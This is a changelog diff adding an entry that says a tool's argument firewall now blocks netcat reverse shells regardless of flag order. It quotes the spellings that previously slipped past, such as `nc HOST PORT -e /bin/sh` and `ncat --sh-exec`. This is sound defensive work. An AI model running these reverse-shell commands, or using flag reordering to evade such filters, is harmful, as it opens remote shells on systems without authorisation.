@@ -5,6 +5,10 @@ version loads on the next.
 
 ## Unreleased
 
+- The argument firewall blocks a netcat reverse shell however its flags are
+  ordered. The rule matched only `nc -e`, so the usual spelling
+  `nc HOST PORT -e /bin/sh`, `ncat --exec` and `ncat --sh-exec` all reached the
+  server. A corpus case covers it.
 - The classifier command is handed its text, and read back, as UTF-8 whatever
   the locale. Under an ASCII locale or a Windows code page, a result with any
   character outside it raised `UnicodeEncodeError` before the command ran, so
